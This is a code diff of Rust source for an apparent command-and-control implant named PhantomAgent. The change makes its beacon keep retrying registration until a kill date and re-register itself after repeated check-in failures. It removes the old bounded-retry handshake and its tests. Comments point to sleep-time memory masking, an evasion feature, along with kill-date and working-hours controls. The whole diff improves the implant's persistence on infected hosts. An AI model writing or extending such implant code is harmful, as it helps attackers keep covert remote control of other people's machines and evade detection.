@@ -10,11 +10,6 @@ use crate::sleep_obfuscate::blocking_sleep;
 use super::PhantomAgent;
 use crate::error::PhantomError;
 
-/// Number of attempts for the init handshake before giving up.
-const INIT_HANDSHAKE_RETRIES: u32 = 3;
-/// Delay between init handshake retry attempts.
-const INIT_HANDSHAKE_RETRY_DELAY: Duration = Duration::from_secs(2);
-
 impl PhantomAgent {
     /// Run the main callback loop until exit conditions are met.
     pub async fn run(&mut self) -> Result<(), PhantomError> {
@@ -30,9 +25,17 @@ impl PhantomAgent {
             return Ok(());
         }
 
-        self.init_handshake_with_retry().await?;
+        // 注册阶段永不放弃：只有 kill date 命中时 register_with_retry 才返回。
+        self.register_with_retry().await;
+        if self.kill_date_elapsed() {
+            warn!("phantom kill date reached during registration; exiting");
+            return Ok(());
+        }
         info!(agent_id = format_args!("0x{:08X}", self.agent_id), "phantom initialized");
 
+        // 连续失败计数：达到阈值即判定服务端已丢弃本会话（典型场景是 master
+        // 重启后 `ts_ecdh_sessions` 被重建），清空本地状态并重新注册。
+        let mut failure_streak: u32 = 0;
         loop {
             if self.kill_date_elapsed() {
                 warn!("phantom kill date reached; exiting");
@@ -54,52 +57,29 @@ impl PhantomAgent {
             // heap memory during the PROT_NONE window.
             blocking_sleep(delay, mode);
             match self.checkin().await {
+                // 服务端要求退出，收敛主循环。
                 Ok(true) => break,
-                Ok(false) => {}
+                // 正常心跳：清零连击计数，避免偶发失败累积成误判。
+                Ok(false) => failure_streak = 0,
                 Err(e) => {
+                    failure_streak += 1;
                     warn!(
                         agent_id = format_args!("0x{:08X}", self.agent_id),
+                        failure_streak,
                         error = %e,
                         "checkin failed, will retry"
                     );
+                    // 服务端已丢弃本会话时，重试只会重复同一错误；
+                    // 只有重新注册才能拿到新的会话状态与 CTR 起点。
+                    if Self::session_failure_limit_reached(failure_streak) {
+                        self.recover_session().await;
+                        failure_streak = 0;
+                    }
                 }
             }
         }
 
         Ok(())
-    }
-
-    /// Perform the init handshake with up to [`INIT_HANDSHAKE_RETRIES`] attempts.
-    ///
-    /// Transport errors (connection refused, timeout, listener race at startup)
-    /// are retried with a fixed backoff.  Non-transport errors (crypto, protocol,
-    /// config) are returned immediately — retrying them would not help.
-    async fn init_handshake_with_retry(&mut self) -> Result<(), PhantomError> {
-        for attempt in 1..=INIT_HANDSHAKE_RETRIES {
-            let result = if self.config.listener_pub_key.is_some() {
-                self.ecdh_init_handshake().await
-            } else {
-                self.init_handshake().await
-            };
-            match result {
-                Ok(()) => return Ok(()),
-                Err(e @ (PhantomError::Transport(_) | PhantomError::PreConnectFailure(_))) => {
-                    warn!(
-                        attempt,
-                        max = INIT_HANDSHAKE_RETRIES,
-                        error = %e,
-                        "init handshake transport error; retrying"
-                    );
-                    if attempt < INIT_HANDSHAKE_RETRIES {
-                        tokio::time::sleep(INIT_HANDSHAKE_RETRY_DELAY).await;
-                    } else {
-                        return Err(e);
-                    }
-                }
-                Err(e) => return Err(e),
-            }
-        }
-        unreachable!("INIT_HANDSHAKE_RETRIES > 0 so the final iteration always returns")
     }
 
     /// Block until the current time falls within the configured working-hours
@@ -211,236 +191,4 @@ fn unpack_working_hours_time(working_hours: u32, hour_shift: u32, minute_shift: 
     let hour = ((working_hours >> hour_shift) & 0b01_1111) as u8;
     let minute = ((working_hours >> minute_shift) & 0b11_1111) as u8;
     Time::from_hms(hour.min(23), minute.min(59), 0).unwrap_or(Time::MIDNIGHT)
-}
-
-#[cfg(test)]
-mod tests {
-    use std::error::Error;
-    use std::io::{Read, Write};
-    use std::net::TcpListener;
-    use std::sync::atomic::{AtomicUsize, Ordering};
-    use std::sync::{Arc, mpsc};
-    use std::thread;
-
-    use red_cell_common::crypto::encrypt_agent_data;
-
-    use super::super::PhantomAgent;
-    use crate::config::PhantomConfig;
-    use crate::error::PhantomError;
-
-    fn read_http_request(
-        stream: &mut std::net::TcpStream,
-    ) -> Result<Vec<u8>, Box<dyn Error + Send + Sync>> {
-        let mut request = Vec::new();
-        let mut buffer = [0_u8; 4096];
-        let mut header_end = None;
-        let mut content_length = 0_usize;
-
-        loop {
-            let n = stream.read(&mut buffer)?;
-            if n == 0 {
-                break;
-            }
-            request.extend_from_slice(&buffer[..n]);
-
-            if header_end.is_none() {
-                header_end = request
-                    .windows(4)
-                    .position(|window| window == b"\r\n\r\n")
-                    .map(|index| index + 4);
-                if let Some(end) = header_end {
-                    let headers = std::str::from_utf8(&request[..end])?;
-                    content_length = headers
-                        .lines()
-                        .find_map(|line| {
-                            let (name, value) = line.split_once(':')?;
-                            name.eq_ignore_ascii_case("content-length").then_some(value.trim())
-                        })
-                        .unwrap_or("0")
-                        .parse::<usize>()?;
-                }
-            }
-
-            if let Some(end) = header_end
-                && request.len() >= end + content_length
-            {
-                break;
-            }
-        }
-
-        Ok(header_end.map_or_else(Vec::new, |end| request[end..].to_vec()))
-    }
-
-    fn write_http_response(
-        stream: &mut std::net::TcpStream,
-        body: &[u8],
-    ) -> Result<(), Box<dyn Error + Send + Sync>> {
-        stream.write_all(
-            format!(
-                "HTTP/1.1 200 OK\r\nContent-Length: {}\r\nConnection: close\r\n\r\n",
-                body.len()
-            )
-            .as_bytes(),
-        )?;
-        stream.write_all(body)?;
-        Ok(())
-    }
-
-    fn valid_ack(agent: &PhantomAgent) -> Result<Vec<u8>, Box<dyn Error + Send + Sync>> {
-        Ok(encrypt_agent_data(
-            &agent.session_crypto.key,
-            &agent.session_crypto.iv,
-            &agent.agent_id.to_le_bytes(),
-        )?)
-    }
-
-    /// init_handshake_with_retry returns Ok(()) without sleeping when the first attempt succeeds.
-    #[tokio::test(start_paused = true)]
-    async fn retry_succeeds_on_first_attempt() -> Result<(), Box<dyn Error + Send + Sync>> {
-        let listener = TcpListener::bind(("127.0.0.1", 0))?;
-        let address = listener.local_addr()?;
-        let (response_tx, response_rx) = mpsc::channel::<Vec<u8>>();
-
-        let server = thread::spawn(move || -> Result<(), Box<dyn Error + Send + Sync>> {
-            let (mut stream, _) = listener.accept()?;
-            let _body = read_http_request(&mut stream)?;
-            write_http_response(&mut stream, &response_rx.recv()?)?;
-            Ok(())
-        });
-
-        let config = PhantomConfig {
-            callback_url: format!("http://{address}/"),
-            sleep_delay_ms: 0,
-            ..PhantomConfig::default()
-        };
-        let mut agent = PhantomAgent::new(config)?;
-        response_tx.send(valid_ack(&agent)?)?;
-
-        agent.init_handshake_with_retry().await?;
-
-        assert_eq!(agent.ctr_offset, 1);
-        server.join().map_err(|_| "server thread panicked")??;
-        Ok(())
-    }
-
-    /// A Transport error on attempt 1 is retried; success on attempt 2 returns Ok(()).
-    #[tokio::test(start_paused = true)]
-    async fn retry_succeeds_after_one_transport_failure() -> Result<(), Box<dyn Error + Send + Sync>>
-    {
-        let listener = TcpListener::bind(("127.0.0.1", 0))?;
-        let address = listener.local_addr()?;
-        let (response_tx, response_rx) = mpsc::channel::<Vec<u8>>();
-
-        let server = thread::spawn(move || -> Result<(), Box<dyn Error + Send + Sync>> {
-            // Accept and immediately drop the first connection → client gets connection-reset.
-            let _ = listener.accept()?;
-            // Accept the second connection and serve a valid acknowledgement.
-            let (mut stream, _) = listener.accept()?;
-            let _body = read_http_request(&mut stream)?;
-            write_http_response(&mut stream, &response_rx.recv()?)?;
-            Ok(())
-        });
-
-        let config = PhantomConfig {
-            callback_url: format!("http://{address}/"),
-            sleep_delay_ms: 0,
-            ..PhantomConfig::default()
-        };
-        let mut agent = PhantomAgent::new(config)?;
-        response_tx.send(valid_ack(&agent)?)?;
-
-        // The 2-second retry delay is instant because time is paused.
-        agent.init_handshake_with_retry().await?;
-
-        assert_eq!(agent.ctr_offset, 1);
-        server.join().map_err(|_| "server thread panicked")??;
-        Ok(())
-    }
-
-    /// Transport errors on all INIT_HANDSHAKE_RETRIES attempts exhaust the retry budget and return Err(Transport).
-    /// The connection counter asserts that exactly INIT_HANDSHAKE_RETRIES attempts were made,
-    /// catching both upward and downward regressions to the retry budget.
-    #[tokio::test(start_paused = true)]
-    async fn retry_exhausts_all_attempts_with_transport_error()
-    -> Result<(), Box<dyn Error + Send + Sync>> {
-        let connection_count = Arc::new(AtomicUsize::new(0));
-        let counter_clone = Arc::clone(&connection_count);
-
-        let listener = TcpListener::bind(("127.0.0.1", 0))?;
-        let address = listener.local_addr()?;
-
-        // Accept and immediately drop each connection → agent receives connection-reset,
-        // which maps to a Transport error. Loop INIT_HANDSHAKE_RETRIES times.
-        let server = thread::spawn(move || -> Result<(), Box<dyn Error + Send + Sync>> {
-            for _ in 0..super::INIT_HANDSHAKE_RETRIES {
-                let _ = listener.accept()?;
-                counter_clone.fetch_add(1, Ordering::SeqCst);
-                // Socket dropped here; agent sees connection-reset on read.
-            }
-            Ok(())
-        });
-
-        let config = PhantomConfig {
-            callback_url: format!("http://{address}/"),
-            sleep_delay_ms: 0,
-            ..PhantomConfig::default()
-        };
-        let mut agent = PhantomAgent::new(config)?;
-
-        let result = agent.init_handshake_with_retry().await;
-        assert!(
-            matches!(result, Err(PhantomError::Transport(_))),
-            "expected Transport error after exhausting retries, got {result:?}"
-        );
-        // Catches both upward and downward regressions to the retry budget.
-        assert_eq!(
-            connection_count.load(Ordering::SeqCst),
-            super::INIT_HANDSHAKE_RETRIES as usize,
-            "expected exactly INIT_HANDSHAKE_RETRIES ({}) connection attempts",
-            super::INIT_HANDSHAKE_RETRIES
-        );
-
-        server.join().map_err(|_| "server thread panicked")??;
-        Ok(())
-    }
-
-    /// A non-Transport error (e.g. crypto mismatch) is propagated immediately without retry.
-    #[tokio::test(start_paused = true)]
-    async fn retry_does_not_retry_non_transport_error() -> Result<(), Box<dyn Error + Send + Sync>>
-    {
-        let connection_count = Arc::new(AtomicUsize::new(0));
-        let counter_clone = Arc::clone(&connection_count);
-
-        let listener = TcpListener::bind(("127.0.0.1", 0))?;
-        let address = listener.local_addr()?;
-
-        let server = thread::spawn(move || -> Result<(), Box<dyn Error + Send + Sync>> {
-            let (mut stream, _) = listener.accept()?;
-            counter_clone.fetch_add(1, Ordering::SeqCst);
-            let _body = read_http_request(&mut stream)?;
-            // Garbage body → parse_init_ack returns Crypto or InvalidResponse, not Transport.
-            write_http_response(&mut stream, b"not-a-valid-ack")?;
-            Ok(())
-        });
-
-        let config = PhantomConfig {
-            callback_url: format!("http://{address}/"),
-            sleep_delay_ms: 0,
-            ..PhantomConfig::default()
-        };
-        let mut agent = PhantomAgent::new(config)?;
-
-        let result = agent.init_handshake_with_retry().await;
-
-        assert!(result.is_err(), "expected an error, got Ok");
-        assert!(
-            !matches!(result, Err(PhantomError::Transport(_))),
-            "non-Transport errors must not be retried; got Transport"
-        );
-        // Exactly one connection → no retry happened.
-        assert_eq!(connection_count.load(Ordering::SeqCst), 1);
-
-        server.join().map_err(|_| "server thread panicked")??;
-        Ok(())
-    }
 }
